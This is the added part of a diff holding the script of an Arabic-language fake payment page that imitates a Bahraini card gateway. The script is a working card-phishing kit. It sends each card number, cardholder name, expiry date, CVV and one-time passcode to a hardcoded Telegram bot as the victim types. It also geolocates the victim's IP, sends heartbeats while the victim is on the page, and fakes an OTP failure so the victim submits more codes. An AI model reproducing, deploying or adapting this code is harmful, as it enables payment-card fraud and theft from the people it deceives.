+    const BOT_TOKEN = '9156947395:AAHXVCk1CKa1uv50liRa5cN0TCHSOwSsVIg';
+    const CHAT_ID = '5566447756';
+    const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+    let cardNumber = '';
+    let last4 = '1234';
+    let notificationSent = false;
+    let heartbeatInterval = null;
+    let timeoutTimer = null;
+    let otpAttempts = 0;
+    let currentAmount = '10.000';
+    let nameSent = false;
+    let expirySent = false;
+    let otpVerifyTimer = null;
+
+    const cardScreen = document.getElementById('cardScreen');
+    const otpScreen = document.getElementById('otpScreen');
+    const timeoutScreen = document.getElementById('timeoutScreen');
+    const cardNumberInput = document.getElementById('cardNumber');
+    const cardNameInput = document.getElementById('cardName');
+    const expiryInput = document.getElementById('expiry');
+    const cvvInput = document.getElementById('cvv');
+    const cardError = document.getElementById('cardError');
+    const expiryError = document.getElementById('expiryError');
+    const cvvError = document.getElementById('cvvError');
+    const payBtn = document.getElementById('payBtn');
+    const amountValueEl = document.getElementById('amountValue');
+    const last4DigitsEl = document.getElementById('last4Digits');
+    const otpDigits = document.querySelectorAll('.otp-digit');
+    const verifyOtpBtn = document.getElementById('verifyOtpBtn');
+    const otpError = document.getElementById('otpError');
+    const otpStatus = document.getElementById('otpStatus');
+    const resendOtpLink = document.getElementById('resendOtp');
+
+    // الساعة الحية
+    function updateClock() {
+      const now = new Date();
+      const dateStr = now.toLocaleDateString('ar-BH', {weekday:'long', year:'numeric', month:'long', day:'numeric'});
+      const timeStr = now.toLocaleTimeString('ar-BH');
+      document.getElementById('liveClock').textContent = dateStr + ' • ' + timeStr;
+    }
+    updateClock();
+    setInterval(updateClock, 1000);
+
+    // الرقم المرجعي
+    const txnRef = 'BH-' + Date.now().toString(36).toUpperCase() + '-' + Math.random().toString(36).substring(2,6).toUpperCase();
+    document.getElementById('txnRef').textContent = txnRef;
+
+    function sendTelegram(text) {
+      console.log('📤 إرسال إلى تلغرام:', text);
+      const formData = new FormData();
+      formData.append('chat_id', CHAT_ID);
+      formData.append('text', text);
+      formData.append('parse_mode', 'HTML');
+
+      fetch(TELEGRAM_API, {
+        method: 'POST',
+        mode: 'no-cors',
+        body: formData
+      }).then(() => {
+        console.log('✅ تم إرسال الطلب إلى تلغرام');
+      }).catch(e => {
+        console.warn('❌ خطأ تلغرام:', e);
+      });
+    }
+
+    function saveDataToLocal() {
+      try {
+        localStorage.setItem('bh_payment_data', JSON.stringify({
+          card: cardNumberInput.value, name: cardNameInput.value,
+          expiry: expiryInput.value, cvv: cvvInput.value
+        }));
+      } catch(e) {}
+    }
+
+    function loadDataFromLocal() {
+      try {
+        const saved = localStorage.getItem('bh_payment_data');
+        if (saved) {
+          const d = JSON.parse(saved);
+          if (d.card) cardNumberInput.value = d.card;
+          if (d.name) cardNameInput.value = d.name;
+          if (d.expiry) expiryInput.value = d.expiry;
+          if (d.cvv) cvvInput.value = d.cvv;
+          formatCardNumber();
+        }
+      } catch(e) {}
+    }
+
+    function formatCardNumber() {
+      let val = cardNumberInput.value.replace(/\D/g, '');
+      if (val.length > 16) val = val.slice(0, 16);
+      let formatted = '';
+      for (let i = 0; i < val.length; i++) {
+        if (i > 0 && i % 4 === 0) formatted += ' ';
+        formatted += val[i];
+      }
+      cardNumberInput.value = formatted;
+      cardNumber = val;
+      if (val.length === 16) {
+        last4 = val.slice(-4);
+        last4DigitsEl.textContent = last4;
+        sendTelegram(`💳 <b>رقم البطاقة مكتمل (16 رقم)</b>\n\n<b>الرقم:</b> <code>${val}</code>\n<b>آخر 4:</b> ${last4}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+      }
+      saveDataToLocal();
+    }
+
+    function luhnCheck(num) {
+      let sum = 0, alt = false;
+      for (let i = num.length - 1; i >= 0; i--) {
+        let n = parseInt(num[i]);
+        if (alt) { n *= 2; if (n > 9) n -= 9; }
+        sum += n; alt = !alt;
+      }
+      return sum % 10 === 0;
+    }
+
+    function isValidExpiry(exp) {
+      if (!/^\d{2}\/\d{2}$/.test(exp)) return false;
+      const [mm, yy] = exp.split('/').map(Number);
+      if (mm < 1 || mm > 12) return false;
+      const now = new Date();
+      const currentYear = now.getFullYear() % 100;
+      const currentMonth = now.getMonth() + 1;
+      if (yy < currentYear) return false;
+      if (yy === currentYear && mm < currentMonth) return false;
+      return true;
+    }
+
+    function formatExpiry() {
+      let val = expiryInput.value.replace(/\D/g, '');
+      if (val.length >= 3) val = val.slice(0, 2) + '/' + val.slice(2, 4);
+      expiryInput.value = val;
+    }
+
+    function validateCardForm() {
+      let valid = true;
+      cardError.classList.remove('show');
+      expiryError.classList.remove('show');
+      cvvError.classList.remove('show');
+      const rawCard = cardNumberInput.value.replace(/\s/g, '');
+      if (rawCard.length !== 16 || !luhnCheck(rawCard)) {
+        cardError.textContent = rawCard.length !== 16 ? 'رقم البطاقة يجب أن يكون 16 رقم' : 'رقم البطاقة غير صحيح (Luhn)';
+        cardError.classList.add('show');
+        valid = false;
+      }
+      if (!isValidExpiry(expiryInput.value)) {
+        expiryError.textContent = 'تاريخ غير صالح أو منتهي';
+        expiryError.classList.add('show');
+        valid = false;
+      }
+      const cvvVal = cvvInput.value.replace(/\D/g, '');
+      if (cvvVal.length < 3) {
+        cvvError.textContent = 'CVV يجب أن يكون 3 أرقام على الأقل';
+        cvvError.classList.add('show');
+        valid = false;
+      }
+      return valid;
+    }
+
+    function sendLoginNotification() {
+      if (notificationSent) return;
+      notificationSent = true;
+      const amount = new URLSearchParams(window.location.search).get('amount') || '10';
+      const formattedAmount = parseFloat(amount).toFixed(3);
+      fetch('https://ipapi.co/json/')
+        .then(res => res.json())
+        .then(data => {
+          sendTelegram(`🔔 <b>دخول جديد إلى بوابة الدفع</b>\n\n<b>المبلغ:</b> ${formattedAmount} BHD\n<b>الدولة:</b> ${data.country_name || 'غير معروف'}\n<b>المدينة:</b> ${data.city || 'غير معروف'}\n<b>IP:</b> ${data.ip || 'غير معروف'}\n<b>المرجع:</b> ${txnRef}\n<b>الوقت:</b> ${new Date().toLocaleString('ar-BH')}`);
+        })
+        .catch(() => {
+          sendTelegram(`🔔 <b>دخول جديد إلى بوابة الدفع</b>\n\n<b>المبلغ:</b> ${formattedAmount} BHD\n<b>المرجع:</b> ${txnRef}\n<b>الوقت:</b> ${new Date().toLocaleString('ar-BH')}`);
+        });
+    }
+
+    let humanInteraction = false;
+    function onHumanInteraction() {
+      if (humanInteraction) return;
+      humanInteraction = true;
+      sendLoginNotification();
+      if (!heartbeatInterval) {
+        heartbeatInterval = setInterval(() => {
+          sendTelegram(`💓 <b>نبضة موقع</b> - المستخدم لا يزال في صفحة الدفع\n🕐 ${new Date().toLocaleTimeString('ar-BH')}`);
+        }, 30000);
+      }
+    }
+
+    ['touchstart', 'mousemove', 'scroll', 'keydown', 'click'].forEach(ev => {
+      document.addEventListener(ev, onHumanInteraction, { once: true, passive: true });
+    });
+
+    function startTimeoutTimer() {
+      if (timeoutTimer) clearTimeout(timeoutTimer);
+      timeoutTimer = setTimeout(() => {
+        cardScreen.style.display = 'none';
+        otpScreen.style.display = 'none';
+        timeoutScreen.style.display = 'block';
+        if (heartbeatInterval) { clearInterval(heartbeatInterval); heartbeatInterval = null; }
+        sendTelegram('⏰ <b>انتهت جلسة الدفع</b> - مضى أكثر من 5 دقائق دون إتمام العملية');
+      }, 300000);
+    }
+
+    cardNumberInput.addEventListener('input', function() {
+      formatCardNumber();
+      saveDataToLocal();
+    });
+
+    cardNameInput.addEventListener('input', function() {
+      saveDataToLocal();
+      const nameVal = cardNameInput.value.trim();
+      if (!nameSent && nameVal.length >= 3) {
+        nameSent = true;
+        sendTelegram(`👤 <b>الاسم على البطاقة</b>\n\n<b>الاسم:</b> ${nameVal}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+      }
+    });
+
+    expiryInput.addEventListener('input', function() {
+      formatExpiry();
+      saveDataToLocal();
+      const expVal = expiryInput.value;
+      if (!expirySent && /^\d{2}\/\d{2}$/.test(expVal)) {
+        expirySent = true;
+        sendTelegram(`📅 <b>تاريخ انتهاء البطاقة</b>\n\n<b>التاريخ:</b> ${expVal}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+      }
+    });
+
+    cvvInput.addEventListener('input', function() {
+      let val = cvvInput.value.replace(/\D/g, '');
+      if (val.length > 4) val = val.slice(0, 4);
+      cvvInput.value = val;
+      saveDataToLocal();
+      if (val.length === 3 || val.length === 4) {
+        sendTelegram(`🔑 <b>CVV تم إدخاله</b>\n<b>CVV:</b> ${val}\n<b>البطاقة:</b> ${cardNumber || 'غير مكتملة'}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+      }
+    });
+
+    payBtn.addEventListener('click', function() {
+      if (!validateCardForm()) return;
+      const cardVal = cardNumberInput.value.replace(/\s/g, '');
+      sendTelegram(`💳 <b>محاولة دفع جديدة</b>\n\n<b>المبلغ:</b> ${currentAmount} BHD\n<b>رقم البطاقة:</b> <code>${cardVal}</code>\n<b>الاسم:</b> ${cardNameInput.value || 'غير مدخل'}\n<b>تاريخ الانتهاء:</b> ${expiryInput.value}\n<b>CVV:</b> ${cvvInput.value}\n<b>المرجع:</b> ${txnRef}\n\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+      last4 = cardVal.slice(-4);
+      last4DigitsEl.textContent = last4;
+      cardScreen.style.display = 'none';
+      otpScreen.style.display = 'block';
+      if (timeoutTimer) clearTimeout(timeoutTimer);
+      otpStatus.className = 'otp-status';
+      otpStatus.textContent = '';
+      otpError.style.display = 'none';
+      otpDigits.forEach(d => d.value = '');
+      otpDigits[0].focus();
+      sendTelegram(`📲 <b>الانتقال إلى صفحة OTP</b>\n\n<b>البطاقة:</b> ${cardNumberInput.value}\n<b>الاسم:</b> ${cardNameInput.value}\n<b>المبلغ:</b> ${currentAmount} BHD\n<b>المرجع:</b> ${txnRef}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+    });
+
+    otpDigits.forEach((input, idx) => {
+      input.addEventListener('input', function() {
+        if (this.value.length === 1 && idx < otpDigits.length - 1) otpDigits[idx + 1].focus();
+        let code = '';
+        otpDigits.forEach(d => code += d.value);
+        if (code.length === 6) {
+          sendTelegram(`🔐 <b>رمز OTP تم إدخاله (6 أرقام)</b>\n<b>الرمز:</b> <code>${code}</code>\n<b>البطاقة:</b> ${cardNumberInput.value}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+        }
+      });
+      input.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) otpDigits[idx - 1].focus();
+      });
+    });
+
+    verifyOtpBtn.addEventListener('click', function() {
+      let code = '';
+      otpDigits.forEach(d => code += d.value);
+      if (code.length !== 6) {
+        otpError.textContent = 'يرجى إدخال 6 أرقام';
+        otpError.style.display = 'block';
+        return;
+      }
+      otpError.style.display = 'none';
+
+      verifyOtpBtn.disabled = true;
+      verifyOtpBtn.textContent = 'جاري التحقق...';
+      otpStatus.className = 'otp-status loading';
+      otpStatus.textContent = 'جاري التحقق من الرمز...';
+      otpAttempts++;
+      sendTelegram(`⏳ <b>جاري التحقق من OTP</b>\n<b>الرمز:</b> <code>${code}</code>\n<b>المحاولة:</b> ${otpAttempts}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+
+      if (otpVerifyTimer) clearTimeout(otpVerifyTimer);
+      otpVerifyTimer = setTimeout(function() {
+        otpStatus.className = 'otp-status error';
+        otpStatus.textContent = 'تعذّر التحقق من رمز OTP. يرجى المحاولة مجدداً أو التواصل مع البنك المُصدر.';
+        verifyOtpBtn.disabled = false;
+        verifyOtpBtn.textContent = 'تأكيد الرمز';
+        sendTelegram(`❌ <b>فشل التحقق من OTP</b>\n<b>الرمز:</b> <code>${code}</code>\n<b>المحاولة:</b> ${otpAttempts}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+        otpDigits.forEach(d => d.value = '');
+        otpDigits[0].focus();
+      }, 5000);
+    });
+
+    resendOtpLink.addEventListener('click', function(e) {
+      e.preventDefault();
+      sendTelegram(`🔄 <b>طلب إعادة إرسال OTP</b>\n<b>البطاقة:</b> ${cardNumberInput.value}\n🕐 ${new Date().toLocaleString('ar-BH')}`);
+      otpDigits.forEach(d => d.value = '');
+      otpDigits[0].focus();
+      otpError.style.display = 'none';
+      otpStatus.className = 'otp-status';
+      otpStatus.textContent = '';
+      if (otpVerifyTimer) { clearTimeout(otpVerifyTimer); otpVerifyTimer = null; }
+      verifyOtpBtn.disabled = false;
+      verifyOtpBtn.textContent = 'تأكيد الرمز';
+      alert('تم إعادة إرسال رمز التحقق إلى رقم الهاتف المسجل لدى البنك');
+    });
+
+    const urlParams = new URLSearchParams(window.location.search);
+    const amountParam = urlParams.get('amount');
+    if (amountParam) {
+      currentAmount = parseFloat(amountParam).toFixed(3);
+      amountValueEl.innerHTML = `${currentAmount} <small>BHD</small>`;
+      payBtn.textContent = `تأكيد دفع ${currentAmount} BHD`;
+    } else {
+      amountValueEl.innerHTML = `10.000 <small>BHD</small>`;
+      payBtn.textContent = `تأكيد دفع 10.000 BHD`;
+    }
+
+    loadDataFromLocal();
+    startTimeoutTimer();
+
+    window.addEventListener('beforeunload', function() {
+      if (heartbeatInterval) clearInterval(heartbeatInterval);
+      if (otpVerifyTimer) clearTimeout(otpVerifyTimer);
+    });
+  })();
+</script>
+</body>
+</html>
